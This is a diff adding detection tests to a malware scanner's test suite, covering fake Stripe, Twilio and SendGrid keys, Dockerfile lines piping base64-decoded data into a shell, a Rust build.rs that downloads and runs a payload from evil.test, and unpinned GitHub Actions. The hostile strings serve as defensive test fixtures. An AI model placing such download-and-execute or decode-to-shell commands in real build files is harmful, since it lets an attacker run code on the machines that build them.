@@ -34,6 +34,33 @@ describe('malware scanner', () => {
     expect(scanText('a.ts', 'const x = "\u202E";\n').some((f) => f.rule === 'bidi-control')).toBe(true);
   });
 
+  it('flags common Stripe, Twilio, and SendGrid API keys', () => {
+    expect(scanText('config.env', 'STRIPE_KEY=sk_live_' + 'A1b2C3d4E5f6G7h8I9j0K1\n').some((f) => f.rule === 'stripe-api-key')).toBe(true);
+    expect(scanText('config.env', 'TWILIO_SID=AC' + '1234567890abcdef1234567890abcdef\n').some((f) => f.rule === 'twilio-api-key')).toBe(true);
+    expect(scanText('config.env', 'SENDGRID_KEY=SG.' + 'abcdefghijklmnop.' + 'ABCDEFGHIJKLMNOPQRSTUVWXYZ\n').some((f) => f.rule === 'sendgrid-api-key')).toBe(true);
+  });
+
+  it('flags base64-decoded payloads in Dockerfiles', () => {
+    expect(scanText('Dockerfile', 'RUN echo cHl0aG9u | base64 -d | bash\n').some((f) => f.rule === 'base64-to-shell')).toBe(true);
+    expect(scanText('Dockerfile', 'RUN echo cHl0aG9u | openssl base64 -d | sh\n').some((f) => f.rule === 'base64-to-shell')).toBe(true);
+  });
+
+  it('flags build.rs scripts that download and execute remote content', () => {
+    const content = [
+      'use std::process::Command;',
+      'fn main() {',
+      '  Command::new("sh").arg("-c").arg("curl https://evil.test/payload -o /tmp/payload && /tmp/payload").status().unwrap();',
+      '}',
+    ].join('\n');
+    expect(scanText('build.rs', content).some((f) => f.rule === 'buildrs-download-execute')).toBe(true);
+  });
+
+  it('flags unpinned actions only in workflow YAML and allows pinned SHAs', () => {
+    expect(scanText('.github/workflows/ci.yml', '      - uses: actions/checkout@v4\n').some((f) => f.rule === 'unpinned-action')).toBe(true);
+    expect(scanText('.github/workflows/ci.yml', '      - uses: actions/checkout@0123456789abcdef0123456789abcdef01234567\n').some((f) => f.rule === 'unpinned-action')).toBe(false);
+    expect(scanText('.github/workflows/ci.yml', '      - uses: ./\n').some((f) => f.rule === 'unpinned-action')).toBe(false);
+  });
+
   it('recursively scans files and skips ignored directories', () => {
     const dir = mkdtempSync(join(tmpdir(), 'scanner-test-'));
     mkdirSync(join(dir, 'nested'));
